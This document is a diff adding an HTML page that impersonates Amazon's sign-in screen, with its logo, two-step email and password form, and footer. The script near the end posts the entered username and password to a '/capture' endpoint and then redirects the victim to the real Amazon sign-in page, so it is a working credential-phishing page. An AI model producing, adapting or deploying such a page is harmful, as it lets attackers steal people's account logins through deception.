@@ -1,0 +1,128 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Amazon Sign-In</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Crect width='100' height='100' rx='8' fill='%23232f3e'/%3E%3Cpath d='M24 62c12 8 30 12 46 4' fill='none' stroke='%23ff9900' stroke-width='5' stroke-linecap='round'/%3E%3Cpath d='M64 58l8 5-9 3' fill='%23ff9900'/%3E%3C/svg%3E">
+<style>
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+body{font-family:Arial,sans-serif;background:rgb(255,255,255);color:rgb(15,17,17);min-height:100vh;display:flex;flex-direction:column;align-items:center}
+.top-bar{width:100%;display:flex;justify-content:center;padding:14px 18px 10px;background:#fff}
+.amz-logo svg{display:block}
+.main-wrap{flex:1;width:100%;max-width:350px;padding:14px 18px 20px}
+.card{border:1px solid #ddd;border-radius:8px;padding:22px 26px}
+.step{display:none}
+.step.active{display:block}
+h1{font-size:28px;font-weight:400;color:rgb(15,17,17);margin-bottom:14px;line-height:1.2}
+.field{margin-bottom:14px}
+.field label{display:block;font-size:13px;font-weight:700;color:rgb(15,17,17);padding-left:2px;margin-bottom:4px}
+.amz-input{width:100%;border:1px solid rgb(136,140,140);border-radius:8px;padding:5px 11px;font-size:14px;color:rgb(15,17,17);outline:none;font-family:inherit;background:#fff;height:32px;transition:border-color .1s,box-shadow .1s}
+.amz-input:focus{border-color:rgb(0,113,133);box-shadow:0 0 3px 2px rgba(0,113,133,.5)}
+.err-msg{color:#c40000;font-size:12px;margin-top:4px;display:none}
+.err-msg.show{display:block}
+.amz-btn-gold{width:100%;background:#ffd814;border:1px solid #fcd200;border-radius:8px;padding:7px 10px;font-size:13px;color:rgb(15,17,17);font-family:inherit;cursor:pointer;transition:background .15s;margin-top:10px}
+.amz-btn-gold:hover{background:#f7ca00}
+.amz-btn-gold:disabled{opacity:.6;cursor:default}
+.legal-text{font-size:12px;color:#555;margin-top:14px;line-height:1.5}
+.legal-text a{color:rgb(33,98,161);text-decoration:none}
+.legal-text a:hover{text-decoration:underline;color:#c45500}
+.help-link{font-size:13px;margin-top:14px}
+.help-link a{color:rgb(33,98,161);text-decoration:none}
+.help-link a:hover{text-decoration:underline;color:#c45500}
+.section-divider{border:none;border-top:1px solid #e7e7e7;margin:18px 0 14px}
+.business-section{margin-top:0}
+.business-section .biz-title{font-size:13px;font-weight:700;color:rgb(15,17,17);margin-bottom:4px}
+.business-section a{color:rgb(33,98,161);text-decoration:none;font-size:13px}
+.business-section a:hover{text-decoration:underline;color:#c45500}
+.email-chip-row{display:flex;align-items:center;gap:8px;margin-bottom:14px;font-size:13px}
+#emailChip{font-weight:700}
+.change-link{color:rgb(33,98,161);text-decoration:none;font-size:13px;cursor:pointer}
+.change-link:hover{text-decoration:underline;color:#c45500}
+.keep-row{display:flex;align-items:center;gap:6px;margin-top:12px;font-size:13px}
+.keep-row input{width:14px;height:14px}
+.keep-row .details{color:rgb(33,98,161);text-decoration:none;font-size:12px}
+footer{width:100%;padding:20px 18px 16px;text-align:center;margin-top:20px;background:linear-gradient(to bottom,rgba(0,0,0,.03),rgba(0,0,0,.08))}
+footer::before{content:'';display:block;width:100%;height:1px;background:linear-gradient(to right,#fff,#ddd 20%,#ddd 80%,#fff);margin-bottom:16px}
+.footer-links{display:flex;justify-content:center;gap:18px;margin-bottom:6px}
+.footer-links a{color:rgb(33,98,161);text-decoration:none;font-size:12px}
+.footer-links a:hover{text-decoration:underline;color:#c45500}
+.copyright{font-size:12px;color:#555}
+</style>
+</head>
+<body>
+<div class="top-bar">
+  <a href="#" class="amz-logo">
+    <svg width="103" height="31" viewBox="0 0 603 182" xmlns="http://www.w3.org/2000/svg">
+      <g fill="#0f1111">
+        <path d="M374.1 142.3c-35.8 26.4-87.7 40.5-132.4 40.5-62.7 0-119.1-23.2-161.8-61.7-3.4-3-0.4-7.2 3.7-4.8 46.1 26.8 103.1 42.9 161.9 42.9 39.7 0 83.4-8.2 123.6-25.3 6-2.6 11.1 4 5 8.4z" fill="#ff9900"/>
+        <path d="M388.4 126.2c-4.6-5.9-30.3-2.8-41.8-1.4-3.5.4-4.1-2.6-0.9-4.9 20.5-14.4 54.1-10.3 58-5.4 3.9 4.9-1 39-20.3 55.3-2.9 2.5-5.7 1.2-4.4-2.1 4.3-10.7 13.9-34.8 9.4-41.5z" fill="#ff9900"/>
+        <path d="M348 23.7V7.4c0-2.5 1.9-4.1 4.1-4.1h73c2.3 0 4.2 1.7 4.2 4.1v14c0 2.3-2 5.4-5.4 10l-37.8 54c14-.3 28.8 1.7 41.5 8.8 2.9 1.6 3.6 3.9 3.8 6.2v17.4c0 2.3-2.6 5.1-5.3 3.7-22.1-11.6-51.5-12.9-75.9.1-2.5 1.3-5.1-1.4-5.1-3.7V99.7c0-2.6 0-7 2.6-10.9l43.8-62.8h-38.2c-2.3 0-4.2-1.7-4.3-4.1v-.2z"/>
+        <path d="M124.6 105.9h-22.2c-2.1-.2-3.8-1.8-4-3.8V7.7c0-2.3 1.9-4.1 4.3-4.1h20.7c2.1.1 3.9 1.8 4 3.9v12.9h.4c5.4-12.9 15.5-18.9 29.2-18.9 13.9 0 22.6 6 28.9 18.9 5.3-12.9 17.5-18.9 30.5-18.9 9.3 0 19.4 3.8 25.6 12.4 7 9.5 5.6 23.4 5.6 35.5l0 52.2c0 2.3-1.9 4.2-4.3 4.2h-22.1c-2.2-.2-4-2-4-4.2V53.1c0-4.8.4-16.7-.6-21.1-1.7-7.5-6.7-9.6-13.2-9.6-5.4 0-11.1 3.6-13.4 9.4-2.3 5.8-2.1 15.4-2.1 21.3v48.6c0 2.3-1.9 4.2-4.3 4.2h-22.1c-2.2-.2-4-2-4-4.2l-.1-48.6c0-12.6 2.1-31.2-13.8-31.2-16 0-15.4 18.1-15.4 31.2v48.6c0 2.3-1.9 4.2-4.3 4.2z"/>
+        <path d="M481.4 1.5c32.8 0 50.6 28.2 50.6 64 0 34.6-19.6 62.1-50.6 62.1-32.3 0-49.9-28.2-49.9-63.3 0-35.3 17.8-62.8 49.9-62.8zm.2 23.2c-16.3 0-17.3 22.2-17.3 36.1 0 13.9-.2 43.5 17.1 43.5 17.1 0 17.9-23.9 17.9-38.4 0-9.6-.4-21-3.2-30.1-2.5-7.9-7.3-11.1-14.5-11.1z"/>
+        <path d="M559.7 105.9h-22c-2.2-.2-4-2-4-4.2l0-94.1c.2-2.1 2-3.8 4.3-3.8h20.5c2 .1 3.6 1.5 4 3.3v14.4h.4c6.3-13.4 15.1-19.7 30.6-19.7 9.9 0 19.5 3.6 25.7 13.4 5.8 9.1 5.8 24.4 5.8 35.4v51.6c-.2 2.1-2.1 3.7-4.3 3.7h-22.2c-2-.2-3.7-1.7-3.9-3.7V52c0-12.4 1.4-30.5-14-30.5-5.4 0-10.4 3.6-12.9 9.2-3.1 7-3.5 14-3.5 21.3v49.7c0 2.3-2 4.2-4.4 4.2h-.1z"/>
+        <path d="M304.3 60.9c0 8.6.2 15.8-4.1 23.4-3.5 6.2-9 10-15.1 10-8.4 0-13.3-6.4-13.3-15.8 0-18.6 16.6-22 32.5-22v4.4zm22.1 53.4c-1.5 1.3-3.5 1.4-5.2.5-7.3-6.1-8.6-8.9-12.6-14.7-12.1 12.3-20.6 16-36.3 16-18.5 0-32.9-11.4-32.9-34.3 0-17.9 9.7-30 23.5-35.9 12-5.2 28.7-6.2 41.5-7.6v-2.8c0-5.2.4-11.4-2.7-15.9-2.7-4-7.8-5.7-12.3-5.7-8.4 0-15.8 4.3-17.6 13.2-.4 2-1.8 3.9-3.8 4l-21.4-2.3c-1.8-.4-3.7-1.8-3.2-4.5C249.6 6.3 271.2 0 290.6 0c9.9 0 22.8 2.6 30.6 10.2 9.9 9.5 8.9 22.2 8.9 36v32.6c0 9.8 4.1 14.1 7.9 19.4 1.4 1.9 1.7 4.1-.1 5.5-4.4 3.7-12.3 10.5-16.6 14.4l-.9-3.8z"/>
+        <path d="M54.9 60.9c0 8.6.2 15.8-4.1 23.4-3.5 6.2-9 10-15.1 10-8.4 0-13.3-6.4-13.3-15.8 0-18.6 16.6-22 32.5-22v4.4zm22.1 53.4c-1.4 1.3-3.5 1.4-5.2.5-7.3-6.1-8.6-8.9-12.6-14.7-12 12.3-20.6 16-36.3 16C4.4 116.1 0 104.7 0 81.8 0 63.9 9.7 51.8 23.5 45.9c12-5.2 28.7-6.2 41.5-7.6v-2.8c0-5.2.4-11.4-2.7-15.9-2.6-4-7.8-5.7-12.3-5.7-8.4 0-15.8 4.3-17.6 13.2-.4 2-1.8 3.9-3.8 4L7.2 28.8c-1.8-.4-3.7-1.8-3.2-4.5C10 .3 31.6-6 51 0c9.9 2.6 22.8 5.2 30.6 12.8 9.9 9.5 8.9 22.2 8.9 36v32.6c0 9.8 4.1 14.1 7.9 19.4 1.4 1.9 1.7 4.1-.1 5.5-4.4 3.7-12.3 10.5-16.6 14.4l-.7-4z"/>
+      </g>
+    </svg>
+  </a>
+</div>
+<div class="main-wrap">
+  <div class="card">
+    <form id="loginForm" autocomplete="off">
+      <div id="step1" class="step active">
+        <h1>Sign in or create account</h1>
+        <div class="field">
+          <label for="emailField">Enter mobile number or email</label>
+          <input type="text" id="emailField" class="amz-input" autocomplete="username">
+          <div id="emailErrBox" class="err-msg">We cannot find an account with that email address</div>
+        </div>
+        <button type="button" id="nextBtn" class="amz-btn-gold">Continue</button>
+        <p class="legal-text">By continuing, you agree to Amazon's <a href="#">Conditions of Use</a> and <a href="#">Privacy Notice</a>.</p>
+        <div class="help-link"><a href="#">Need help?</a></div>
+        <hr class="section-divider">
+        <div class="business-section">
+          <p class="biz-title">Buying for work?</p>
+          <a href="#">Create a free business account</a>
+        </div>
+      </div>
+      <div id="step2" class="step">
+        <h1>Sign in</h1>
+        <div class="email-chip-row">
+          <span id="emailChip"></span>
+          <span class="change-link" id="changeBtn">Change</span>
+        </div>
+        <div class="field">
+          <label for="passwordField">Password</label>
+          <input type="password" id="passwordField" class="amz-input" autocomplete="current-password">
+          <div id="pwdErrBox" class="err-msg">Your password is incorrect</div>
+        </div>
+        <button type="submit" id="signInBtn" class="amz-btn-gold">Sign in</button>
+        <label class="keep-row">
+          <input type="checkbox"> Keep me signed in.
+          <a href="#" class="details">Details</a>
+        </label>
+      </div>
+    </form>
+  </div>
+</div>
+<footer>
+  <div class="footer-links">
+    <a href="#">Conditions of Use</a>
+    <a href="#">Privacy Notice</a>
+    <a href="#">Help</a>
+  </div>
+  <div class="copyright">&copy; 1996&ndash;2026, Amazon.com, Inc. or its affiliates</div>
+</footer>
+<script>
+var emailField=document.getElementById('emailField'),passwordField=document.getElementById('passwordField'),step1=document.getElementById('step1'),step2=document.getElementById('step2'),emailErrBox=document.getElementById('emailErrBox'),pwdErrBox=document.getElementById('pwdErrBox'),emailChip=document.getElementById('emailChip'),signInBtn=document.getElementById('signInBtn');
+document.getElementById('nextBtn').addEventListener('click',function(){var e=emailField.value.trim();if(!e){emailErrBox.classList.add('show');emailField.focus();return}emailErrBox.classList.remove('show');emailChip.textContent=e;step1.classList.remove('active');step2.classList.add('active');setTimeout(function(){passwordField.focus()},50)});
+emailField.addEventListener('keydown',function(e){if(e.key==='Enter'){e.preventDefault();document.getElementById('nextBtn').click()}});
+emailField.addEventListener('input',function(){emailErrBox.classList.remove('show')});
+passwordField.addEventListener('input',function(){pwdErrBox.classList.remove('show')});
+document.getElementById('changeBtn').addEventListener('click',function(){step2.classList.remove('active');step1.classList.add('active');passwordField.value='';pwdErrBox.classList.remove('show');setTimeout(function(){emailField.focus()},50)});
+document.getElementById('loginForm').addEventListener('submit',function(e){e.preventDefault();var u=emailField.value.trim(),p=passwordField.value;if(!p)return;signInBtn.disabled=true;signInBtn.textContent='Signing in...';fetch('/capture',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({username:u,password:p})}).then(function(r){return r.ok?r.json():{}}).then(function(data){if(data.status==='invalid'){pwdErrBox.classList.add('show');passwordField.value='';signInBtn.disabled=false;signInBtn.textContent='Sign in';passwordField.focus()}else{window.location.href=data.redirect||'https://www.amazon.com/ap/signin'}}).catch(function(){window.location.href='https://www.amazon.com/ap/signin'})});
+document.querySelectorAll('a[href="#"]').forEach(function(a){a.addEventListener('click',function(e){e.preventDefault()})});
+</script>
+</body>
+</html>
